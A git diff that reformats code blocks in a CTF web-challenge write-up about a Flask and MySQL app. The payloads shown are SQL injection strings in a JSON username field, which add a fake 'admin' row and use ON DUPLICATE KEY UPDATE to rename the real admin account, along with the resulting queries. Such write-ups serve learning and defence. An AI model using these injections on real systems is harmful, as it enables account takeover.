@@ -25,9 +25,8 @@ Like the other web challenges from this CTF, we got access to a Docker container
 First, let's take a look at the Dockerfile
 <details>
   <summary>Dockerfile (click to expand)</summary>
-<p>
-```docker
 
+```docker
 FROM python:3.8-alpine
 
 # Install packages
@@ -65,7 +64,7 @@ COPY --chown=root entrypoint.sh /entrypoint.sh
 RUN chmod +x /entrypoint.sh
 ENTRYPOINT ["/entrypoint.sh"]
 ```
-</p>
+
 </details>
 
 We are going to need Flask and some other modules (flask_mysqldb, pyjwt, bcrypt, colorama).  
@@ -106,14 +105,14 @@ First, we add a print statement that prints the SQL query that gets executed. Th
 
 Then, I tried to add another user named 'admin' by modifying the query to insert two users instead of one.  
 The payload that I used for this was
-```json
 
+```json
 {"username":"testuser\", \"invalidpassword\"), (\"admin","password":"adminpassword123"}
 ```
 
 This way, the SQL query became
-```sql
 
+```sql
 INSERT INTO users (username, password) VALUES ("testuser", "invalidpassword"), ("admin", "$2b$12$1JTDmMTYgD/ejwtCy3rwLOF8U6oMKYKeejwkzOCMPbmb1/R2qUVim")
 ```
 
@@ -134,14 +133,14 @@ We can use this in order to either change the admin's password to a known one an
 I went with the later and chose to update the *username* field.  
 
 For that, my payload looked like this
-```json
 
+```json
 {"username":"testuser\", \"invalidpassword\"), (\"admin\", \"admin\") ON DUPLICATE KEY UPDATE username=\"notadmin\" #--", "password":"test123"}
 ```
 
 And the resulting SQL query looked like this
-```sql
 
+```sql
 INSERT INTO users (username, password) VALUES ("testuser", "invalidpassword"), ("admin", "admin") ON DUPLICATE KEY UPDATE username="notadmin" #--", "$2b$12$975Zz1I892U7CuGWFqIlBemvN7yBrbuqRYvDu0liYXcrK5XKMJgSK")
 ```
 
